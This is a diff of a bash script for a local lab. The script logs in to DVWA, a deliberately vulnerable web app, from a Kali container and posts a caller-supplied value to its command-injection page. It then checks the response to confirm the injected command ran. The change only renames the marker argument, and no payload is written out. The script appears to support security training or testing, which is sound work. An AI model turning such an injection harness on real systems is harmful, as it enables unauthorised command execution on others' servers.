@@ -1,12 +1,12 @@
 #!/usr/bin/env bash
-# Usage: dvwa_exec.sh IP_FIELD MARKER [-A USER_AGENT] [-n ENCODED_NOTE].
+# Usage: dvwa_exec.sh IP_FIELD CHECK [-A USER_AGENT] [-n ENCODED_NOTE].
 # Logs in to DVWA (low security) from gd-kali, then posts
 # ip=$1 to the command-injection page. $1 stays one argv item (no nested shell).
 # -A sets the User-Agent; -n adds ?note=ENCODED_NOTE (already URL-encoded) to the path.
 set -euo pipefail
-usage(){ echo "usage: $0 IP_FIELD MARKER [-A USER_AGENT] [-n ENCODED_NOTE]" >&2; exit 2; }
+usage(){ echo "usage: $0 IP_FIELD CHECK [-A USER_AGENT] [-n ENCODED_NOTE]" >&2; exit 2; }
 [ "$#" -ge 2 ] || usage
-IP=$1; MARK=$2; shift 2
+IP=$1; CHECK=$2; shift 2
 UA=(); URL=http://gd-dvwa/vulnerabilities/exec/
 while [ "$#" -gt 0 ]; do
   [ "$#" -ge 2 ] || usage
@@ -37,4 +37,4 @@ resp=$(limactl shell "$VM" -- sudo docker exec gd-kali curl -s -m 90 \
   -b /tmp/dvwa.cookies -c /tmp/dvwa.cookies \
   ${UA[@]+"${UA[@]}"} --data-urlencode "ip=$IP" --data-urlencode "Submit=Submit" \
   "$URL")
-printf '%s' "$resp" | grep -qF "ref-$MARK" || { echo "FAIL: response lacks ref-$MARK (command did not run)" >&2; exit 1; }
+printf '%s' "$resp" | grep -qF "$CHECK" || { echo "FAIL: response lacks $CHECK (command did not run)" >&2; exit 1; }
